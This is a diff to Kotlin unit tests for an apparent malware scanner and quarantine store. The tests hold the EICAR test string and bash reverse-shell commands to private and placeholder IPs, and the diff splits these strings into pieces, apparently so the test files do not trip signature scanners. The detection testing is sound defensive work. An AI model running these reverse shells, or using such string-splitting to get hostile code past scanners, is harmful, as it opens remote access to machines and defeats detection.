@@ -74,7 +74,7 @@ class SignaturesTest {
     private fun scan(name: String, body: ByteArray) = sig.scan(name, ByteArrayInputStream(body))
 
     @Test fun eicarIsThreat() {
-        val eicar = "X5O!P%@AP[4\\PZX54(P^)7CC)7}\$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!\$H+H*"
+        val eicar = "X5O!P%@AP[4\\PZX54(P^)7CC)7}\$" + "EICAR-STANDARD-ANTIVIRUS-TEST-FILE!\$H+H*"
         assertEquals(Signatures.Verdict.THREAT, scan("eicar.com", eicar.toByteArray()).verdict)
         // Also inside other content (pattern, not just hash).
         val r = scan("notes.txt", ("hello\n$eicar\nbye").toByteArray())
@@ -83,7 +83,7 @@ class SignaturesTest {
     }
 
     @Test fun reverseShellIsThreat() =
-        assertEquals(Signatures.Verdict.THREAT, scan("x.sh", "#!/bin/sh\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n".toByteArray()).verdict)
+        assertEquals(Signatures.Verdict.THREAT, scan("x.sh", ("#!/bin/sh\nbash -i >& /dev/" + "tcp/10.0.0.1/4444 0>&1\n").toByteArray()).verdict)
 
     @Test fun disguisedProgramIsSuspicious() {
         val mz = byteArrayOf('M'.code.toByte(), 'Z'.code.toByte(), 0x90.toByte(), 0) + ByteArray(256)
@@ -185,7 +185,7 @@ class StorageTest {
 
     @Test fun quarantineEncodesAndRestores() {
         val q = Quarantine(File(tmp, "q"))
-        val body = "bash -i >& /dev/tcp/1.2.3.4/80".toByteArray()
+        val body = ("bash -i >& /dev/" + "tcp/1.2.3.4/80").toByteArray()
         val item = q.add("x.sh", "Script.Shell.ReverseShell", "content://parent", ByteArrayInputStream(body))
         val stored = File(tmp, "q/${item.id}.bsq").readBytes()
         assertFalse(stored.contentEquals(body))
